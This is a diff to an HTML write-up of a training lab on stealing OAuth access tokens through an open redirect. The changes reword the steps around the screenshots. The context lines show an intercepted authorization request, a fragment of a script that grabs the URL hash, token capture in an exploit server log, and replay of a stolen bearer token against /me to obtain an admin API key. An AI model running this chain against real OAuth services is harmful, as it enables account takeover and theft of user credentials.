@@ -470,8 +470,9 @@
 <hr />
 <h2 id="3-exploitation-walkthrough">3. Exploitation Walkthrough</h2>
 <h3 id="31-mapping-the-oauth-implicit-flow">3.1 Mapping the OAuth Implicit Flow</h3>
-<p>Upon accessing the target web application and signing in as <code>wiener:peter</code>, we intercepted the OAuth authorization request:</p>
+<p>Upon accessing the target blog application:</p>
 <p><img alt="Evidence 2 — Lab 22: Stealing OAuth Access Tokens via Open Redirect" src="../images/Pasted%20image%2020261225142332.png" /></p>
+<p>Signing in with the provided credentials (<code>wiener:peter</code>) redirected us to the OAuth sign-in page, where we intercepted the authorization request:</p>
 <p><img alt="Evidence 3 — Lab 22: Stealing OAuth Access Tokens via Open Redirect" src="../images/Pasted%20image%2020261225144719.png" /></p>
 <pre><code class="language-http">GET /auth?client_id=x2pefhhl3pe9suah6e2ke&amp;redirect_uri=https://&lt;TARGET_HOST&gt;/oauth-callback&amp;response_type=token&amp;nonce=-1028532134&amp;scope=openid%20profile%20email HTTP/2
 Host: &lt;OAUTH_SERVER&gt;
@@ -502,12 +503,14 @@ if (!document.location.hash) {
 }
 &lt;/script&gt;
 </code></pre>
-<p>Delivering the exploit to the victim captured the administrator's <code>access_token</code> in the exploit server access log.</p>
+<p>We hosted the payload on the exploit server and stored it:</p>
 <p><img alt="Evidence 10 — Lab 22: Stealing OAuth Access Tokens via Open Redirect" src="../images/Pasted%20image%2020261225151559.png" /></p>
+<p>Delivering the exploit to the victim captured the administrator's <code>access_token</code> in the exploit server access log:</p>
 <p><img alt="Evidence 11 — Lab 22: Stealing OAuth Access Tokens via Open Redirect" src="../images/Pasted%20image%2020261225151622.png" /></p>
 <h3 id="34-retrieving-the-administrators-api-key-via-me">3.4 Retrieving the Administrator's API Key via <code>/me</code></h3>
-<p>Using the stolen token on the client application UI alone did not display the API key, so we inspected Burp Proxy History and found the OAuth resource endpoint <code>GET /me</code>.</p>
+<p>Using the stolen token on the client application's My Account UI alone left the API key hidden (<code>[hidden]</code>):</p>
 <p><img alt="Evidence 12 — Lab 22: Stealing OAuth Access Tokens via Open Redirect" src="../images/Pasted%20image%2020261225152427.png" /></p>
+<p>Inspecting Burp Proxy HTTP history revealed the OAuth resource endpoint <code>GET /me</code>, which returns the user's <code>apikey</code> in JSON:</p>
 <p><img alt="Evidence 13 — Lab 22: Stealing OAuth Access Tokens via Open Redirect" src="../images/Pasted%20image%2020261225152405.png" /></p>
 <p>Replaying <code>GET /me</code> in Burp Repeater with <code>Authorization: Bearer &lt;STOLEN_ACCESS_TOKEN&gt;</code> returned the administrator's profile and API key (<code>czI5io2fvpsWlokeC2CGCxBF597jvh3A</code>):</p>
 <p><img alt="Evidence 14 — Lab 22: Stealing OAuth Access Tokens via Open Redirect" src="../images/Pasted%20image%2020261225152220.png" /></p>
